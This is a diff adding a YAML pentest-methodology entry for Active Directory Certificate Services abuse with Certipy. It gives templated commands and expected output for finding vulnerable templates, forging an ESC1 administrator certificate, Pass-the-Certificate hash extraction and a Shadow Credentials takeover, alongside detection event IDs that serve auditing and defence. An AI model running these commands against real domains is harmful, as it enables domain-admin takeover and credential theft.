@@ -1,0 +1,100 @@
+id: adcs
+title: Active Directory Certificate Services (AD CS & Certipy)
+category: ad
+description: Comprehensive methodology from Orange Cyberdefense mindmap for auditing and exploiting AD CS certificate templates (ESC1-ESC8), Shadow Credentials, and Pass-the-Certificate.
+triggers:
+  ports:
+    - 80
+    - 443
+    - 389
+    - 445
+    - 88
+tags:
+  - adcs
+  - certipy
+  - shadow-credentials
+  - esc1
+  - certificates
+techniques:
+  - id: adcs-certipy-find
+    title: AD CS Vulnerable Certificate Template Discovery (Certipy)
+    phase: enumeration
+    purpose: Query Active Directory Certificate Services to detect misconfigured and exploitable certificate templates (ESC1, ESC2, ESC3, ESC4, ESC8).
+    commands:
+      - cmd: certipy find -u '{{USERNAME}}@{{DOMAIN|corp.local}}' -p '{{PASSWORD}}' -dc-ip {{TARGET}} -vulnerable -stdout
+    expectedOutput:
+      - '[*] Finding certificate templates...'
+      - '[!] Vulnerabilities'
+      - '    ESC1: Client Authentication, Enrollee Supplies Subject, Any Purpose'
+      - '    Template: UserTemplate'
+    commonMistakes:
+      - Not supplying `-dc-ip` if DNS is unable to resolve Domain Controller FQDN.
+    why: Certificate templates with permissive enrollment + client-auth EKU (ESC1-8) let low-priv users obtain certs that authenticate as anyone.
+    detection: Enumeration of the CA/templates via LDAP; certificate enrollment spikes and odd SANs are the real detection point.
+    references:
+      - https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/ad-certificates/
+    tags:
+      - adcs
+      - ad
+      - misconfig
+  - id: adcs-esc1-request
+    title: ESC1 Template Request with Administrator UPN SAN
+    phase: exploitation
+    purpose: Request an enrollment certificate supplying the Domain Administrator UPN as an alternate Subject Alternative Name (SAN).
+    commands:
+      - cmd: certipy req -u '{{USERNAME}}@{{DOMAIN|corp.local}}' -p '{{PASSWORD}}' -ca '{{CA_NAME|CORP-CA}}' -template '{{TEMPLATE|UserTemplate}}' -upn 'administrator@{{DOMAIN|corp.local}}' -dc-ip {{TARGET}}
+    expectedOutput:
+      - '[*] Requesting certificate...'
+      - '[*] Successfully requested certificate'
+      - '[*] Saved certificate and private key to `administrator.pfx`'
+    commonMistakes:
+      - Ensure template name and CA name match exact casing from `certipy find` output.
+    why: An ESC1 template lets the enrollee specify an arbitrary SAN, so you request a cert as a Domain Admin and authenticate with it.
+    detection: Certificate issued (event 4886/4887) with a SAN that mismatches the requester — a high-fidelity ADCS abuse signal.
+    references:
+      - https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/ad-certificates/
+    tags:
+      - adcs
+      - ad
+      - privesc
+  - id: adcs-pass-the-certificate
+    title: Pass-the-Certificate & NTLM Hash Extraction
+    phase: exploitation
+    purpose: Authenticate against the Domain Controller using the `.pfx` certificate to retrieve the Administrator TGT and plaintext NTLM hash.
+    commands:
+      - cmd: certipy auth -pfx administrator.pfx -dc-ip {{TARGET}}
+    expectedOutput:
+      - '[*] Got TGT for `administrator@corp.local`'
+      - '[*] Got NTLM hash: administrator:500:aad3b4...:31d6cfe0d16ae931b73c59d7e0c089c0:::'
+    commonMistakes:
+      - Sync your clock with the DC if Kerberos rejects timestamp.
+    why: A client-auth certificate is sufficient to request a Kerberos TGT via PKINIT; the TGT then yields the account’s NT hash through UnPAC-the-hash, so the cert is a password-independent key that survives password resets.
+    detection: PKINIT pre-authentication (4768 with a certificate) for an account that normally uses passwords, often from an unusual host — a high-fidelity AD CS abuse signal.
+    references:
+      - https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/ad-certificates/
+    tags:
+      - adcs
+      - ad
+      - pkinit
+      - credential-theft
+  - id: adcs-shadow-credentials
+    title: Shadow Credentials Attack (msDS-KeyCredentialLink)
+    phase: exploitation
+    purpose: If you have GenericWrite/WriteProperty on a user or computer account, write shadow credentials to take over the account without changing its password.
+    commands:
+      - cmd: certipy shadow auto -u '{{USERNAME}}@{{DOMAIN|corp.local}}' -p '{{PASSWORD}}' -account '{{TARGET_ACCOUNT|DC$}}' -dc-ip {{TARGET}}
+    expectedOutput:
+      - '[*] Generating certificate...'
+      - '[*] Successfully updated `msDS-KeyCredentialLink`'
+      - '[*] Got NTLM hash for `DC$`'
+    commonMistakes:
+      - Requires functional KDC PKINIT support on the Domain Controller.
+    why: Writing to a target’s msDS-KeyCredentialLink adds an alternate certificate credential (Key Trust), letting you PKINIT as that account without touching its password — any GenericWrite/WriteProperty becomes full takeover.
+    detection: LDAP writes to msDS-KeyCredentialLink (4662 on the object) followed by PKINIT auth; Microsoft/Whisker-style key additions are the tell.
+    references:
+      - https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/ad-certificates/
+    tags:
+      - adcs
+      - ad
+      - acl-abuse
+      - takeover
